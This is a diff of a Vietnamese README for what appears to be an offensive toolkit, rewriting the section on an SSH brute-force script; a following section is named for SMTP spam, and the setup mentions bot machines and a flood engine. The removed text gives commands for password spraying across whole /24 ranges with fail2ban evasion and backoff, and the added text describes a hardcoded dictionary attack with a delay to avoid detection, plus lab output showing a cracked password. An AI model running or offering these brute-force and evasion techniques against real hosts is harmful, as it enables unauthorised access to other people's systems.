@@ -22,43 +22,35 @@ python3 -m pip install -r requirements.txt   # paramiko
 Tuỳ chọn: `hping3` (engine dự phòng cho k3), `dig` (fallback phân tích MX cho k2),
 `cc`/`gcc` trên bot (để build engine C — nhanh nhất).
 
-## 1. `k1_bruteforce_ssh.py`
+## 1. `ssh_bruteforce.py`
+Script thực hiện tấn công từ điển (Dictionary Attack) cơ bản vào giao thức SSH sử dụng thư viện `paramiko`. Cấu hình mục tiêu và từ điển được khai báo trực tiếp trong mã nguồn (Hardcoded).
 
 ```bash
-# 1 host, nhiều user, wordlist
-python3 k1_bruteforce_ssh.py 203.0.113.10 -u root -u admin -P words.txt -t 32 --rate 20
-
-# nhiều host, password spray (1 mật khẩu cho nhiều user — tránh lockout)
-python3 k1_bruteforce_ssh.py --targets hosts.txt -U users.txt \
-    --password 'Summer2026!' --mode spray -t 16 --host-parallel 8
-
-# quét cả dải /24
-python3 k1_bruteforce_ssh.py 203.0.113.0/24 -p 22 -u root -P words.txt \
-    -t 24 --host-parallel 16 --report report.json
-
-# thử private key
-python3 k1_bruteforce_ssh.py 203.0.113.10 -U users.txt --key ~/.ssh/id_rsa
+# Chạy kịch bản tấn công (Cấu hình IP, User, Wordlist trong file code trước khi chạy)
+python3 ssh_bruteforce.py
 ```
 
 Điểm chính:
+- Cơ chế hoạt động: Đọc danh sách mật khẩu từ file password.txt, thiết lập kết nối TCP tới cổng 22 của IP mục tiêu và gửi yêu cầu xác thực (auth_password). Quá trình lặp lại cho đến khi tìm thấy mật khẩu đúng hoặc hết danh sách.
+- Cấu hình linh hoạt: Các biến HOST, USER, WORDLIST được khai báo ở đầu file giúp dễ dàng thay đổi mục tiêu cho các kịch bản Lab khác nhau.
+- Cơ chế Delay: Sử dụng time.sleep(1) sau mỗi lần thử sai để tránh gây nghẽn kết nối hoặc bị hệ thống phát hiện (giống hành vi người dùng thật).
+- Xử lý lỗi: Phân biệt rõ ràng giữa lỗi xác thực (paramiko.AuthenticationException - sai mật khẩu) và lỗi kết nối mạng (Exception - timeout, từ chối kết nối).
+- Kết quả: In trực tiếp trạng thái ra màn hình Terminal. Dừng ngay lập tức và in ra mật khẩu chính xác khi đăng nhập thành công.
 
-- 3 chế độ: `combo` (user × pass), `spray` (pass × user), `userpass` (mỗi user hết wordlist).
-- `--rate` là rate limit **toàn cục**; `--delay` / `--jitter` làm nhịp không đều.
-- Tự phát hiện host bắt đầu chặn (fail2ban/reset): 3 lỗi mạng liên tiếp → backoff
-  luỹ thừa, `--dead-after` lỗi → bỏ host, đi tiếp host khác.
-- Resume: đọc `ssh_hits.jsonl` cũ, bỏ qua cặp `host:user` đã có.
-- Kết quả: `ssh_hits.jsonl` (JSON có evidence `id -un`), `ssh_hits.txt`
-  (`user:pass@host:port`), `--report` ghi báo cáo tổng hợp từng host.
-- Phân loại lỗi trong báo cáo cuối: `auth-failed`, `network:timeout`,
-  `password-auth-disabled:[...]`, `not-ssh`, `blocked/rate-limited`…
+Kết quả đo trong lab (Máy Kali tấn công máy Ubuntu, user User, wordlist 9 dòng, mật khẩu đúng ở dòng 9):
+[*] Bắt đầu tấn công SSH Brute-force tới 192.168.1.20 (User: User)...
 
-Kết quả đo trong lab (sshd thật, 3 user, 101 mật khẩu):
+[-] Thất bại: 123456
+[-] Thất bại: admin
+[-] Thất bại: password
+[-] Thất bại: letmein
+[-] Thất bại: qwerty
+[-] Thất bại: root
+[-] Thất bại: 12345678
+[-] Thất bại: 111111
+[+] THÀNH CÔNG! Username: User | Password: Admin123
 
-```
-[+] HIT 127.0.0.1:2222 bot1:BotLab!2026 (bot1)
-[*] Hoan tat 1/1 host trong 11.9s | 101 lan thu (8.5/s) | 1 hit
-[*] Loi: auth-failed=100
-```
+[-] Tấn công kết thúc.
 
 ## 2. `k2_spam_smtp.py`
 
